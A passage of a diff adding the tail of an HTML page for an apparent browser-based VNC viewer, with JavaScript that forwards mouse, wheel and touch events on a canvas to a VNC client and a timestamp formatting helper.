+                canvas.addEventListener('touchmove', (e) => handleCanvasTouch(e, 'touchmove'));
+            }
+        });
+
+        function handleCanvasMouse(e, type) {
+            if (!window.vncClient) return;
+
+            const rect = e.target.getBoundingClientRect();
+            const scale = window.vncClient.scale || 1;
+
+            const x = Math.round((e.clientX - rect.left) / scale);
+            const y = Math.round((e.clientY - rect.top) / scale);
+
+            window.vncClient.sendInputEvent(type, { x, y, button: e.button });
+        }
+
+        function handleCanvasWheel(e) {
+            if (!window.vncClient) return;
+
+            const rect = e.target.getBoundingClientRect();
+            const scale = window.vncClient.scale || 1;
+
+            const x = Math.round((e.clientX - rect.left) / scale);
+            const y = Math.round((e.clientY - rect.top) / scale);
+
+            window.vncClient.sendInputEvent('wheel', { x, y, deltaX: e.deltaX, deltaY: e.deltaY });
+        }
+
+        function handleCanvasTouch(e, type) {
+            if (!window.vncClient) return;
+
+            const rect = e.target.getBoundingClientRect();
+            const scale = window.vncClient.scale || 1;
+
+            // Use first touch point
+            const touch = e.touches[0] || e.changedTouches[0];
+            if (!touch) return;
+
+            const x = Math.round((touch.clientX - rect.left) / scale);
+            const y = Math.round((touch.clientY - rect.top) / scale);
+
+            window.vncClient.sendInputEvent(type, { x, y });
+
+            e.preventDefault(); // Prevent scrolling
+        }
+
+        // Make VNCClient globally accessible
+        window.VNCClient = VNCClient;
+    </script>
+
+    <!-- Template helper functions -->
+    <script>
+        // Format timestamp to local string
+        function formatTime(timestamp) {
+            if (!timestamp) return 'Never';
+            const date = new Date(timestamp * 1000);
+            return date.toLocaleString();
+        }
+    </script>
+</body>
+
+</html>
